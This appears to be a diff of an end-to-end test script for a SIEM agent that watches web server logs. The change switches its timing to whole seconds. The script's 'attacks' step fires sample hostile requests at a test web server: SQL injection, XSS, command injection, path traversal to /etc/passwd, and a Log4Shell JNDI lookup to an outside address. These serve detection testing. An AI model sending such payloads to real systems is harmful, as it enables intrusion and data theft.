@@ -50,7 +50,7 @@ psql() { vm server "sudo docker exec -i siem-postgres-1 psql -U siem -AtX -F ' |
 events() { vm server "sudo docker exec -i siem-clickhouse-1 sh -c 'export CLICKHOUSE_PASSWORD; clickhouse client --user \"\$CLICKHOUSE_USER\" --database \"\$CLICKHOUSE_DB\"'" <<<"$1"; }
 
 step "follow the README"
-begin="$(date +%s.%N)"
+begin="$(date +%s)" # a log of a web server has whole seconds only
 command="$(awk '/^##+ / { on = $0 == "### Watch a web server" } /^```/ { code = 0 } on && code; on && $0 == "```sh" { code = 1 }' README.md)"
 [[ "$command" == "sudo sh sentrix-agent-linux.sh --web" ]] || fail "the README has another command: $command"
 vm server "sudo siem-admin agent package linux --address $address" >/dev/null
@@ -114,7 +114,7 @@ step "rotate the logs while visitors come"
 vm shop 'sudo logrotate --force /etc/logrotate.d/nginx && sudo logrotate --force /etc/logrotate.d/apache2; ls -l /var/log/nginx /var/log/apache2'
 
 step "attacks"
-begin="$(date +%s.%N)"
+begin="$(date +%s)" # a log of a web server has whole seconds only
 {
   printf '%s\n' "/item?id=1%20%55NION%20%53ELECT%201,2" "/item?id=1%2527%2520OR%25201%253D1" "/p?q=%253Cscript%253Ealert(1)" "/.env" "/ping?host=127.0.0.1%3Bwhoami" \
     "/x?f=..%2f..%2f..%2fetc%2fpasswd" "/ --user-agent 'sqlmap/1.9.12'" "/ --user-agent '\${jndi:ldap://203.0.113.7/a}'" "/?rest_route=/batch/v1 --user-agent wp2shell --data a=b"
